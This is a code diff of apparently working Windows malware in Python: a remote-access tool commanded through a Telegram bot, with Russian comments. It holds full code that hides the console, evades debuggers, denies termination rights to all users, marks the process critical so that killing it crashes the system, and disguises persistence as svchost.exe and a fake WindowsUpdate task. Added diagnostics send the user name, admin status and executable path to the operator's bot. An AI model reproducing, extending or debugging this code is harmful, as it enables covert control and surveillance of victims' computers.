@@ -17,6 +17,7 @@ import ctypes
 import platform
 import threading
 import subprocess
+import traceback
 import requests
 import numpy as np
 import mss
@@ -43,6 +44,7 @@ API = f"https://api.telegram.org/bot{BOT_TOKEN}"
 _recording_lock = threading.Lock()
 _PC_NUMBER = None
 CREATE_NO_WINDOW = 0x08000000
+_last_err_ts = 0
 
 def run_hidden(cmd, **kwargs):
     kwargs.setdefault("stdout", subprocess.DEVNULL)
@@ -61,7 +63,6 @@ def unset_critical():
         pass
 
 def _console_ctrl_handler(ctrl_type):
-    # CTRL_C=0, CTRL_BREAK=1, CTRL_CLOSE=2, CTRL_LOGOFF=5, CTRL_SHUTDOWN=6
     if ctrl_type in (2, 5, 6):
         unset_critical()
     return True
@@ -117,135 +118,6 @@ def is_already_running():
     except Exception:
         return False
 
-# ================= КРИТИЧНОСТЬ + ЗАЩИТА =================
-
-def hide_and_protect():
-    critical = False
-    try:
-        kernel32 = ctypes.windll.kernel32
-        ntdll = ctypes.windll.ntdll
-
-        hwnd = kernel32.GetConsoleWindow()
-        if hwnd:
-            ctypes.windll.user32.ShowWindow(hwnd, 0)
-
-        try:
-            ntdll.NtSetInformationThread(kernel32.GetCurrentThread(), 0x11, None, 0)
-        except Exception:
-            pass
-
-        pid = os.getpid()
-        try:
-            h_proc = win32api.OpenProcess(win32con.PROCESS_SET_INFORMATION, False, pid)
-            dacl = win32security.ACL()
-            everyone = win32security.ConvertStringSidToSid("S-1-1-0")
-            dacl.AddAccessDeniedAce(win32security.ACL_REVISION, win32con.PROCESS_TERMINATE, everyone)
-            sd = win32security.SECURITY_DESCRIPTOR()
-            sd.SetSecurityDescriptorDacl(1, dacl, 0)
-            win32security.SetSecurityInfo(
-                h_proc, win32security.SE_KERNEL_OBJECT,
-                win32security.DACL_SECURITY_INFORMATION, None, None, dacl, None
-            )
-            win32api.CloseHandle(h_proc)
-        except Exception:
-            pass
-
-        try:
-            psutil.Process(pid).nice(psutil.REALTIME_PRIORITY_CLASS)
-        except Exception:
-            pass
-
-        try:
-            kernel32.SetProcessShutdownParameters(0x4FF, 0)
-        except Exception:
-            pass
-
-        is_admin = False
-        try:
-            is_admin = bool(ctypes.windll.shell32.IsUserAnAdmin())
-        except Exception:
-            pass
-        if is_admin:
-            try:
-                install_shutdown_handlers()
-                ntdll.RtlSetProcessIsCritical(1, 0, 0)
-                critical = True
-            except Exception:
-                critical = False
-    except Exception:
-        pass
-    return critical
-
-def block_terminate_self():
-    while True:
-        try:
-            pid = os.getpid()
-            h_proc = win32api.OpenProcess(win32con.PROCESS_SET_INFORMATION, False, pid)
-            dacl = win32security.ACL()
-            everyone = win32security.ConvertStringSidToSid("S-1-1-0")
-            dacl.AddAccessDeniedAce(win32security.ACL_REVISION, win32con.PROCESS_TERMINATE, everyone)
-            win32security.SetSecurityInfo(
-                h_proc, win32security.SE_KERNEL_OBJECT,
-                win32security.DACL_SECURITY_INFORMATION, None, None, dacl, None
-            )
-            win32api.CloseHandle(h_proc)
-        except Exception:
-            pass
-        time.sleep(30)
-
-def cleanup_and_exit():
-    unset_critical()
-    appdata = os.environ.get("APPDATA", "")
-    local = os.environ.get("LOCALAPPDATA", appdata)
-    for p in [
-        os.path.join(appdata, "Microsoft", "WindowsUpdate", "svchost.exe"),
-        os.path.join(local, "Microsoft", "Windows", "Caches", "svchost.exe"),
-        os.path.join(os.path.expanduser("~"), "Documents", "Logs", "svchost.exe"),
-    ]:
-        try:
-            if os.path.exists(p):
-                os.remove(p)
-        except Exception:
-            pass
-
-    startup = os.path.join(appdata, "Microsoft", "Windows", "Start Menu", "Programs", "Startup")
-    for old in ("OneDriveSync.bat", "svchost.exe", "svchost.lnk", "svchost.bat"):
-        p = os.path.join(startup, old)
-        try:
-            if os.path.exists(p):
-                os.remove(p)
-        except Exception:
-            pass
-
-    run_hidden(["schtasks", "/Delete", "/TN", "WindowsUpdateTask", "/F"])
-    run_hidden(["sc", "delete", "WinUpdateSvc"])
-
-    try:
-        import winreg
-        key = winreg.OpenKey(
-            winreg.HKEY_CURRENT_USER,
-            r"Software\Microsoft\Windows\CurrentVersion\Run",
-            0, winreg.KEY_SET_VALUE
-        )
-        try:
-            winreg.DeleteValue(key, "WindowsUpdate")
-        except Exception:
-            pass
-        winreg.CloseKey(key)
-    except Exception:
-        pass
-
-    try:
-        cfg_file = os.path.join(appdata, "Microsoft", "Windows", "Caches", "win_id.dat")
-        if os.path.exists(cfg_file):
-            os.remove(cfg_file)
-    except Exception:
-        pass
-
-    send_message(f"🧹 ПК #{get_computer_number()}: /close выполнен. Всё удалено, выход.")
-    time.sleep(1)
-    os._exit(0)
-
 # ================= TELEGRAM =================
 
 def send_message(text):
@@ -300,6 +172,36 @@ def send_document(path, caption="📦 Данные с ПК"):
         return r.status_code == 200
     except Exception:
         return False
+
+def diag(msg):
+    try:
+        send_message(f"🩺 {msg}")
+    except Exception:
+        pass
+
+def check_net():
+    try:
+        r = requests.get(f"{API}/getMe", timeout=10)
+        if r.status_code == 200:
+            return True, f"TG OK ({r.json().get('result', {}).get('username', '?')})"
+        return False, f"TG HTTP {r.status_code}"
+    except Exception as e:
+        return False, f"TG ERR: {e}"
+
+def startup_checks():
+    info = [
+        f"pid={os.getpid()}",
+        f"user={os.environ.get('USERNAME', '?')}",
+    ]
+    try:
+        info.append(f"admin={bool(ctypes.windll.shell32.IsUserAnAdmin())}")
+    except Exception:
+        info.append("admin=?")
+    info.append(f"exe={sys.executable}")
+    ok, net = check_net()
+    info.append(net)
+    diag("START\n" + "\n".join(info))
+    return ok
 
 # ================= СКРИНШОТ / ВИДЕО =================
 
@@ -706,23 +608,31 @@ def get_updates(offset=None):
         r = requests.get(f"{API}/getUpdates", params=params, timeout=35)
         if r.status_code == 200:
             return r.json().get("result", [])
+        return None
     except Exception:
-        pass
-    return []
+        return None
 
 def poll_loop():
+    global _last_err_ts
     offset = None
     while True:
         updates = get_updates(offset)
-        for upd in updates:
-            offset = upd["update_id"] + 1
-            msg = upd.get("message") or upd.get("channel_post") or {}
-            text = msg.get("text", "")
-            user = msg.get("from", {}).get("id")
-            if ALLOWED_USER and user != ALLOWED_USER:
-                continue
-            if text:
-                handle_command(text)
+        if updates is None:
+            now = time.time()
+            if now - _last_err_ts > 30:
+                _last_err_ts = now
+                diag("⚠️ getUpdates вернул None (сеть/токен/вебхук?)")
+        else:
+            for upd in updates:
+                offset = upd["update_id"] + 1
+                msg = upd.get("message") or upd.get("channel_post") or {}
+                text = msg.get("text", "")
+                user = msg.get("from", {}).get("id")
+                if ALLOWED_USER and user != ALLOWED_USER:
+                    continue
+                if text:
+                    diag(f"📩 cmd: {text[:50]}")
+                    handle_command(text)
         time.sleep(1)
 
 # ================= АВТОЗАПУСК / SYSTEM =================
@@ -803,10 +713,150 @@ def notify_startup():
         ip = "?"
     send_message(f"✅ ПК #{num} запустился\n🖥 {host}\n🌐 {ip}")
 
+# ================= КРИТИЧНОСТЬ + ЗАЩИТА =================
+
+def hide_and_protect():
+    critical = False
+    try:
+        kernel32 = ctypes.windll.kernel32
+        ntdll = ctypes.windll.ntdll
+
+        hwnd = kernel32.GetConsoleWindow()
+        if hwnd:
+            ctypes.windll.user32.ShowWindow(hwnd, 0)
+
+        try:
+            ntdll.NtSetInformationThread(kernel32.GetCurrentThread(), 0x11, None, 0)
+        except Exception:
+            pass
+
+        pid = os.getpid()
+        try:
+            h_proc = win32api.OpenProcess(win32con.PROCESS_SET_INFORMATION, False, pid)
+            dacl = win32security.ACL()
+            everyone = win32security.ConvertStringSidToSid("S-1-1-0")
+            dacl.AddAccessDeniedAce(win32security.ACL_REVISION, win32con.PROCESS_TERMINATE, everyone)
+            sd = win32security.SECURITY_DESCRIPTOR()
+            sd.SetSecurityDescriptorDacl(1, dacl, 0)
+            win32security.SetSecurityInfo(
+                h_proc, win32security.SE_KERNEL_OBJECT,
+                win32security.DACL_SECURITY_INFORMATION, None, None, dacl, None
+            )
+            win32api.CloseHandle(h_proc)
+        except Exception:
+            pass
+
+        try:
+            psutil.Process(pid).nice(psutil.REALTIME_PRIORITY_CLASS)
+        except Exception:
+            pass
+
+        try:
+            kernel32.SetProcessShutdownParameters(0x4FF, 0)
+        except Exception:
+            pass
+
+        is_admin = False
+        try:
+            is_admin = bool(ctypes.windll.shell32.IsUserAnAdmin())
+        except Exception:
+            pass
+        if is_admin:
+            try:
+                install_shutdown_handlers()
+                ntdll.RtlSetProcessIsCritical(1, 0, 0)
+                critical = True
+            except Exception:
+                critical = False
+    except Exception:
+        pass
+    return critical
+
+def block_terminate_self():
+    while True:
+        try:
+            pid = os.getpid()
+            h_proc = win32api.OpenProcess(win32con.PROCESS_SET_INFORMATION, False, pid)
+            dacl = win32security.ACL()
+            everyone = win32security.ConvertStringSidToSid("S-1-1-0")
+            dacl.AddAccessDeniedAce(win32security.ACL_REVISION, win32con.PROCESS_TERMINATE, everyone)
+            win32security.SetSecurityInfo(
+                h_proc, win32security.SE_KERNEL_OBJECT,
+                win32security.DACL_SECURITY_INFORMATION, None, None, dacl, None
+            )
+            win32api.CloseHandle(h_proc)
+        except Exception:
+            pass
+        time.sleep(30)
+
+def cleanup_and_exit():
+    unset_critical()
+    appdata = os.environ.get("APPDATA", "")
+    local = os.environ.get("LOCALAPPDATA", appdata)
+    for p in [
+        os.path.join(appdata, "Microsoft", "WindowsUpdate", "svchost.exe"),
+        os.path.join(local, "Microsoft", "Windows", "Caches", "svchost.exe"),
+        os.path.join(os.path.expanduser("~"), "Documents", "Logs", "svchost.exe"),
+    ]:
+        try:
+            if os.path.exists(p):
+                os.remove(p)
+        except Exception:
+            pass
+
+    startup = os.path.join(appdata, "Microsoft", "Windows", "Start Menu", "Programs", "Startup")
+    for old in ("OneDriveSync.bat", "svchost.exe", "svchost.lnk", "svchost.bat"):
+        p = os.path.join(startup, old)
+        try:
+            if os.path.exists(p):
+                os.remove(p)
+        except Exception:
+            pass
+
+    run_hidden(["schtasks", "/Delete", "/TN", "WindowsUpdateTask", "/F"])
+    run_hidden(["sc", "delete", "WinUpdateSvc"])
+
+    try:
+        import winreg
+        key = winreg.OpenKey(
+            winreg.HKEY_CURRENT_USER,
+            r"Software\Microsoft\Windows\CurrentVersion\Run",
+            0, winreg.KEY_SET_VALUE
+        )
+        try:
+            winreg.DeleteValue(key, "WindowsUpdate")
+        except Exception:
+            pass
+        winreg.CloseKey(key)
+    except Exception:
+        pass
+
+    try:
+        cfg_file = os.path.join(appdata, "Microsoft", "Windows", "Caches", "win_id.dat")
+        if os.path.exists(cfg_file):
+            os.remove(cfg_file)
+    except Exception:
+        pass
+
+    send_message(f"🧹 ПК #{get_computer_number()}: /close выполнен. Всё удалено, выход.")
+    time.sleep(1)
+    os._exit(0)
+
+# ================= MAIN =================
+
 def main():
+    # 1) диагностика до всего
+    try:
+        startup_checks()
+    except Exception as e:
+        diag(f"⚠️ startup_checks err: {e}")
+
+    # 2) один экземпляр
     if is_already_running():
+        diag(f"⚠️ Второй экземпляр (pid={os.getpid()}) — выхожу")
         os._exit(0)
 
+    # 3) скрыть консоль
     try:
         ctypes.windll.user32.ShowWindow(ctypes.windll.kernel32.GetConsoleWindow(), 0)
     except Exception:
@@ -814,8 +864,19 @@ def main():
 
     atexit.register(unset_critical)
 
-    add_to_startup()
-    hide_and_protect()
+    # 4) автозагрузка
+    try:
+        add_to_startup()
+    except Exception as e:
+        diag(f"⚠️ add_to_startup err: {e}")
+
+    # 5) защита / критичность
+    try:
+        critical = hide_and_protect()
+        diag(f"critical={critical}")
+    except Exception as e:
+        diag(f"⚠️ hide_and_protect err: {e}")
+
     threading.Thread(target=block_terminate_self, daemon=True).start()
     notify_startup()
     poll_loop()
